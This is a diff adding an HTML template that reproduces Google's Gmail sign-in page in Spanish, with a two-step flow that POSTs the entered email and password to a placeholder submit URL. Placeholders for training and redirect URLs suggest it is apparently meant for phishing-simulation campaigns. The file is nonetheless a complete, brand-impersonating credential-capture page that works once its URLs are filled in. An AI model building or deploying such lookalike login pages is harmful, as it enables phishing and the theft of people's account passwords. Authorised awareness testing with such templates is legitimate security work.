@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="light dark">
+<title>Gmail: iniciar sesión</title>
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  /* Tema claro por defecto; oscuro si el sistema lo pide (como en tus capturas) */
+  :root{
+    --pagina:#f0f4f9; --card:#fff; --texto:#1f1f1f; --texto2:#444746; --borde:#747775;
+    --enlace:#0b57d0; --btn:#0b57d0; --btn-texto:#fff; --hover:rgba(11,87,208,.08); --error:#b3261e;
+  }
+  @media (prefers-color-scheme:dark){
+    :root{
+      --pagina:#1e1f22; --card:#0e0e0e; --texto:#e3e3e3; --texto2:#c4c7c5; --borde:#8e918f;
+      --enlace:#a8c7fa; --btn:#a8c7fa; --btn-texto:#062e6f; --hover:rgba(168,199,250,.08); --error:#f2b8b5;
+    }
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:"Google Sans","Google Sans Text",Roboto,Arial,sans-serif;color:var(--texto);background:var(--pagina);
+    min-height:100vh;display:flex;flex-direction:column;align-items:center}
+  main{flex:1;width:100%;display:flex;align-items:center;justify-content:center;padding:24px 16px}
+
+  /* ---------- Tarjeta ---------- */
+  .tarjeta{position:relative;overflow:hidden;background:var(--card);border-radius:28px;width:100%;max-width:1040px;
+    min-height:400px;padding:36px 36px 36px}
+  .g{width:40px;height:40px;display:block;margin-bottom:16px}
+  .cuerpo{display:grid;grid-template-columns:1fr 1fr;gap:24px 56px}
+  .pila{display:grid}
+  .pila>.v{grid-area:1/1}
+
+  /* Animación entre pasos: el contenido saliente se desliza y se desvanece */
+  .v{transition:opacity .3s ease,transform .3s ease,visibility 0s}
+  .tarjeta[data-paso="1"] .v2,.tarjeta[data-paso="2"] .v1{opacity:0;visibility:hidden;pointer-events:none;
+    transition:opacity .3s ease,transform .3s ease,visibility 0s .3s}
+  .tarjeta[data-paso="2"] .v1{transform:translateX(-40px)}
+  .tarjeta[data-paso="1"] .v2{transform:translateX(40px)}
+
+  h1{font-size:36px;font-weight:400;line-height:1.2;margin:28px 0 16px}
+  .izq p{font-size:16px;color:var(--texto)}
+  .der{padding-top:14px}
+  .der form.v2{padding-top:44px}
+
+  /* Chip de cuenta */
+  picture{display:contents}
+  .chip{display:inline-flex;align-items:center;gap:8px;height:32px;padding:0 10px 0 4px;border:1px solid var(--borde);
+    border-radius:16px;background:none;color:var(--texto);font:500 14px inherit;font-family:inherit;cursor:pointer}
+  .chip:hover{background:var(--hover)}
+  .chip .icono-cuenta{width:24px;height:24px;display:block;flex:none}
+  .chip .icono-flecha{width:18px;height:18px;display:block;flex:none}
+
+  /* Campos con etiqueta flotante */
+  .campo{position:relative}
+  .campo input{width:100%;height:56px;padding:0 15px;font:400 16px inherit;font-family:inherit;color:var(--texto);
+    background:transparent;border:1px solid var(--borde);border-radius:4px;outline:none;transition:border-color .15s}
+  .campo label{position:absolute;left:11px;top:17px;padding:0 4px;font-size:16px;color:var(--texto2);background:var(--card);
+    pointer-events:none;transition:top .15s ease,font-size .15s ease,color .15s ease}
+  .campo input:focus,.campo input:not(:placeholder-shown){padding-top:4px}
+  .campo input:focus+label,.campo input:not(:placeholder-shown)+label{top:-9px;font-size:12px}
+  .campo input:focus{border:2px solid var(--enlace);padding-left:14px}
+  .campo input:focus+label{color:var(--enlace)}
+  .campo.error input{border:2px solid var(--error);padding-left:14px}
+  .campo.error label{color:var(--error)}
+  .msg-error{display:none;align-items:center;gap:8px;color:var(--error);font-size:12px;margin:8px 0 0 2px}
+  .campo.error+.msg-error{display:flex}
+  .msg-error .icono-error{width:18px;height:18px;display:block;flex:none}
+
+  /* Enlaces y botones */
+  .enlace{color:var(--enlace);font:500 14px inherit;font-family:inherit;background:none;border:none;cursor:pointer;
+    padding:8px 8px;margin:10px 0 0 -8px;border-radius:4px;text-decoration:none;display:inline-block}
+  .enlace:hover{background:var(--hover)}
+  .nota{font-size:14px;color:var(--texto2);margin-top:36px;line-height:1.6}
+  .nota a{color:var(--enlace);font-weight:500;text-decoration:none}
+  .acciones{display:flex;justify-content:flex-end;align-items:center;gap:8px;margin-top:40px}
+  .btn{height:40px;padding:0 24px;border:none;border-radius:20px;font:500 14px inherit;font-family:inherit;cursor:pointer;
+    transition:background .15s,box-shadow .15s}
+  .btn-lleno{background:var(--btn);color:var(--btn-texto)}
+  .btn-lleno:hover{box-shadow:0 1px 3px rgba(0,0,0,.35);filter:brightness(1.06)}
+  .btn-lleno:active{filter:brightness(.94)}
+  .btn-texto{background:none;color:var(--enlace);padding:0 12px}
+  .btn-texto:hover{background:var(--hover)}
+  :focus-visible{outline:3px solid var(--enlace);outline-offset:2px}
+
+  /* Casilla personalizada */
+  .ver{display:flex;align-items:center;gap:14px;margin-top:14px;font-size:14px;cursor:pointer;width:max-content}
+  .ver input{appearance:none;width:18px;height:18px;border:2px solid var(--texto2);border-radius:2px;display:grid;place-items:center;
+    cursor:pointer;margin-left:2px;transition:background .15s,border-color .15s}
+  .ver input:checked{background:var(--enlace);border-color:var(--enlace)}
+  .ver input:checked::after{content:"";width:5px;height:10px;border:solid var(--card);border-width:0 2px 2px 0;transform:translateY(-1px) rotate(45deg)}
+
+  /* Barra de carga superior */
+  .progreso{position:absolute;top:0;left:0;right:0;height:4px;overflow:hidden;opacity:0;transition:opacity .2s}
+  .progreso span{position:absolute;top:0;bottom:0;width:40%;background:var(--enlace);border-radius:2px;animation:barra 1s ease-in-out infinite}
+  .tarjeta.cargando .progreso{opacity:1}
+  @keyframes barra{0%{left:-40%}100%{left:100%}}
+
+  /* ---------- Pie ---------- */
+  footer{width:100%;max-width:1040px;display:flex;justify-content:space-between;align-items:center;padding:0 24px 24px;font-size:12px;color:var(--texto)}
+  .idioma{position:relative;display:flex;align-items:center}
+  .idioma select{appearance:none;border:none;background:transparent;color:inherit;font:500 12px inherit;font-family:inherit;
+    cursor:pointer;padding:12px 28px 12px 12px;border-radius:4px}
+  .idioma select:hover{background:var(--hover)}
+  .idioma select option{color:#000}
+  .idioma .icono-flecha{position:absolute;right:8px;width:18px;height:18px;pointer-events:none}
+  footer nav{display:flex}
+  footer nav a{padding:12px 14px;border-radius:4px;color:inherit;text-decoration:none;font-weight:500}
+  footer nav a:hover{background:var(--hover)}
+
+  @media (max-width:800px){
+    .cuerpo{grid-template-columns:1fr}
+    .tarjeta{padding:24px 16px}
+    h1{font-size:28px;margin-top:16px}
+    .der form.v2{padding-top:0}
+  }
+  @media (prefers-reduced-motion:reduce){*{transition:none!important;animation-duration:2s!important}}
+</style>
+</head>
+<body>
+
+<main>
+  <section class="tarjeta" id="tarjeta" data-paso="1">
+    <div class="progreso"><span></span></div>
+
+    <!-- Logo "G" de Google -->
+    <img class="g" src="assets/google-logo.png" alt="Google" width="40" height="40">
+
+    <div class="cuerpo">
+      <!-- Columna izquierda -->
+      <div class="izq pila">
+        <div class="v v1">
+          <h1>Iniciar sesión</h1>
+          <p>para continuar a Gmail</p>
+        </div>
+        <div class="v v2">
+          <h1>Te damos la bienvenida</h1>
+          <button type="button" class="chip" id="chip" aria-label="Cambiar de cuenta">
+            <picture>
+              <source srcset="assets/cuenta-oscuro.png" media="(prefers-color-scheme: dark)">
+              <img class="icono-cuenta" src="assets/cuenta-claro.png" alt="" width="24" height="24">
+            </picture>
+            <span id="correo-mostrado"></span>
+            <picture>
+              <source srcset="assets/flecha-oscuro.png" media="(prefers-color-scheme: dark)">
+              <img class="icono-flecha" src="assets/flecha-claro.png" alt="" width="18" height="18">
+            </picture>
+          </button>
+        </div>
+      </div>
+
+       <!-- Columna derecha -->
+<div class="der pila">
+  <form class="v v1" id="paso1" novalidate>
+    <div class="campo" id="campo-correo">
+      <input
+        type="email"
+        id="correo"
+        value="{{EMAIL}}"
+        placeholder=" "
+        autocomplete="username"
+        autocapitalize="none"
+        spellcheck="false"
+        required
+      >
+      <label for="correo">Correo electrónico o teléfono</label>
+    </div>
+    <div class="msg-error">
+      <picture>
+        <source srcset="assets/error-oscuro.png" media="(prefers-color-scheme: dark)">
+        <img class="icono-error" src="assets/error-claro.png" alt="" width="18" height="18">
+      </picture>
+      Ingresa un correo electrónico o número de teléfono válido
+    </div>
+    <button type="button" class="enlace" onclick="alert('Aquí iría la recuperación del correo')">¿Olvidaste tu correo electrónico?</button>
+    <p class="nota">¿Esta no es tu computadora? Usa el modo de invitado para acceder de forma privada. <a href="#">Más información sobre el uso del modo de invitado</a></p>
+    <div class="acciones">
+      <button type="button" class="btn btn-texto">Crear cuenta</button>
+      <button type="submit" class="btn btn-lleno">Siguiente</button>
+    </div>
+  </form>
+
+  <form
+    class="v v2"
+    id="paso2"
+    data-sim-form
+    method="post"
+    action="{{SUBMIT_URL}}"
+    data-submit-url="{{SUBMIT_URL}}"
+    data-training-url="{{TRAINING_URL}}"
+    data-redirect-url="{{REDIRECT_URL}}"
+    novalidate
+  >
+    <!-- Campo oculto sincronizado con #correo para que el POST envíe name="email" -->
+    <input type="hidden" id="email" name="email" value="{{EMAIL}}">
+
+    <div class="campo" id="campo-clave">
+      <input
+        type="password"
+        id="clave"
+        name="password"
+        placeholder=" "
+        autocomplete="current-password"
+        required
+      >
+      <label for="clave">Ingresa tu contraseña</label>
+    </div>
+    <div class="msg-error">
+      <picture>
+        <source srcset="assets/error-oscuro.png" media="(prefers-color-scheme: dark)">
+        <img class="icono-error" src="assets/error-claro.png" alt="" width="18" height="18">
+      </picture>
+      Ingresa tu contraseña (mínimo 6 caracteres)
+    </div>
+    <label class="ver"><input type="checkbox" id="mostrar"> Mostrar contraseña</label>
+    <div class="acciones">
+      <button type="button" class="btn btn-texto" onclick="alert('Aquí irían otros métodos de verificación')">Probar otra manera</button>
+      <button type="submit" class="btn btn-lleno">Siguiente</button>
+    </div>
+  </form>
+</div>
+    </div>
+  </section>
+</main>
+
+<footer>
+  <div class="idioma">
+    <select aria-label="Idioma">
+      <option>Español (Latinoamérica)</option>
+      <option>English (United States)</option>
+    </select>
+    <picture>
+      <source srcset="assets/flecha-oscuro.png" media="(prefers-color-scheme: dark)">
+      <img class="icono-flecha" src="assets/flecha-claro.png" alt="" width="18" height="18">
+    </picture>
+  </div>
+  <nav><a href="#">Ayuda</a><a href="#">Privacidad</a><a href="#">Términos</a></nav>
+</footer>
+
+<script>
+  const tarjeta = document.getElementById('tarjeta');
+  const paso1 = document.getElementById('paso1');
+  const paso2 = document.getElementById('paso2');
+  const correo = document.getElementById('correo');
+  const clave = document.getElementById('clave');
+  const regexCorreo = /^[^\s@]+@[^\s@]+\.[^\s@]+$|^\+?\d{7,15}$/;
+  const esperar = ms => new Promise(r => setTimeout(r, ms));
+
+  // Muestra la barra de carga un momento, como hace Google al pulsar "Siguiente"
+  async function cargar(ms = 700) {
+    tarjeta.classList.add('cargando');
+    await esperar(ms);
+    tarjeta.classList.remove('cargando');
+  }
+
+  // Evita que se pueda enfocar lo que está oculto
+  function actualizarFoco() {
+    const p = tarjeta.dataset.paso;
+    paso1.inert = p !== '1';
+    paso2.inert = p !== '2';
+    document.getElementById('chip').disabled = p !== '2';
+  }
+  actualizarFoco();
+
+  const inputEmailHidden = document.getElementById('email');
+
+  // Si {{EMAIL}} viene prellenado desde la plantilla, sincronizarlo al cargar
+  if (correo.value.includes('{{EMAIL}}')) {
+    correo.value = '';
+    if (inputEmailHidden) inputEmailHidden.value = '';
+  } else if (correo.value.trim() && inputEmailHidden) {
+    inputEmailHidden.value = correo.value.trim();
+  }
+
+  // Paso 1: validar correo y pasarlo al Paso 2
+  paso1.addEventListener('submit', async e => {
+    e.preventDefault();
+    const valor = correo.value.trim();
+    const ok = regexCorreo.test(valor);
+    document.getElementById('campo-correo').classList.toggle('error', !ok);
+    if (!ok) { correo.focus(); return; }
+
+    // Sincronizar el correo con el input oculto del Paso 2 (name="email")
+    if (inputEmailHidden) inputEmailHidden.value = valor;
+
+    await cargar();
+    document.getElementById('correo-mostrado').textContent = valor;
+    tarjeta.dataset.paso = '2';
+    actualizarFoco();
+    setTimeout(() => clave.focus(), 320);
+  });
+
+  // Paso 2: validar contraseña y dejar que data-sim-form procese el envío
+  paso2.addEventListener('submit', e => {
+    const ok = clave.value.length >= 6;
+    document.getElementById('campo-clave').classList.toggle('error', !ok);
+
+    if (!ok) {
+      e.preventDefault();
+      e.stopImmediatePropagation(); // Evita que el script de data-sim-form envíe datos inválidos
+      clave.focus();
+      return;
+    }
+
+    // Mostrar animación de carga mientras data-sim-form envía el POST y redirige
+    cargar(900);
+    // NO se usa e.preventDefault() ni location.href aquí para que actúe data-sim-form
+  }, true); // 'true' (fase de captura) asegura que valide antes que el listener de data-sim-form
+
+  // Quitar el error al escribir
+  [correo, clave].forEach(i => i.addEventListener('input', () => i.closest('.campo').classList.remove('error')));
+
+  // Mostrar / ocultar contraseña
+  document.getElementById('mostrar').addEventListener('change', e => {
+    clave.type = e.target.checked ? 'text' : 'password';
+  });
+
+  // Volver al paso 1 desde el chip de la cuenta
+  document.getElementById('chip').addEventListener('click', () => {
+    tarjeta.dataset.paso = '1';
+    actualizarFoco();
+    clave.value = '';
+    setTimeout(() => correo.focus(), 320);
+  });
+</script>
+</body>
+</html>
+
+
